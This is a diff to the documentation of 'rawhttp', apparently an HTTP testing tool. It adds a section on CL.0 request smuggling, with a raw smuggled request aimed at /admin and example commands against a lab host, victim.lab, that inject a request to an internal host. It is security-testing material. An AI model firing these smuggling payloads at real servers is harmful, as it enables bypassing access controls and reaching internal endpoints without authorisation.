@@ -40,7 +40,8 @@ away.
 
 rawhttp generates several classic shapes. In each, **CL** = the server that
 honors `Content-Length`, **TE** = the server that honors `Transfer-Encoding`,
-**0** = the server that sees no body at all; the name is `front.back`.
+**0** = the server that sees no body at all (treats the body as length 0);
+the name is `front.back`.
 
 ### CL.TE — front-end uses Content-Length, back-end uses Transfer-Encoding
 
@@ -211,6 +212,35 @@ one answers instantly.
 rawhttp --smuggle 0.cl --target victim.lab:80 --cl1 100 --timing
 ```
 
+### CL.0 — front-end uses Content-Length, back-end sees no body
+
+The mirror image of 0.CL. The front-end honors `Content-Length` and forwards
+the whole body to the back-end. The back-end **ignores** `Content-Length` —
+it concludes the request has no body (common on routes that don't expect one,
+e.g. a `GET`-style endpoint) — so it parses the forwarded body as a **fresh
+request** and answers it.
+
+```
+POST / HTTP/1.1
+Host: victim
+Content-Length: 32
+
+GET /admin HTTP/1.1
+Host: x
+
+```
+
+Byte-for-byte the same shape as 0.CL; what differs is which end drops the body
+and how you confirm. CL.0 is **self-contained**: `--smuggled` is a complete
+request the back-end runs, so its response (or `--probe`'s) carries the proof.
+The builder is `build_cl_0`; the default `Content-Length` forwards exactly
+`--smuggled`, override with `--cl1` for boundary testing.
+
+```sh
+rawhttp --smuggle cl.0 --target victim.lab:80 \
+        --smuggled $'GET /admin HTTP/1.1\r\nHost: app.internal\r\n\r\n' --probe
+```
+
 ---
 
 ## Confirming a desync (`--probe`)
@@ -259,6 +289,7 @@ rawhttp --smuggle cl.te --target victim.lab:80 --probe --timing
 rawhttp --smuggle te.cl --target victim.lab:80 --probe --timing
 rawhttp --smuggle cl.cl --target victim.lab:80 --cl1 6 --cl2 5 --probe --timing
 rawhttp --smuggle 0.cl --target victim.lab:80 --cl1 100 --timing
+rawhttp --smuggle cl.0 --target victim.lab:80 --probe
 
 # 3. Inspect the exact bytes through Burp
 rawhttp --proxy 127.0.0.1:8080 --smuggle cl.te --target victim.lab:80 --probe
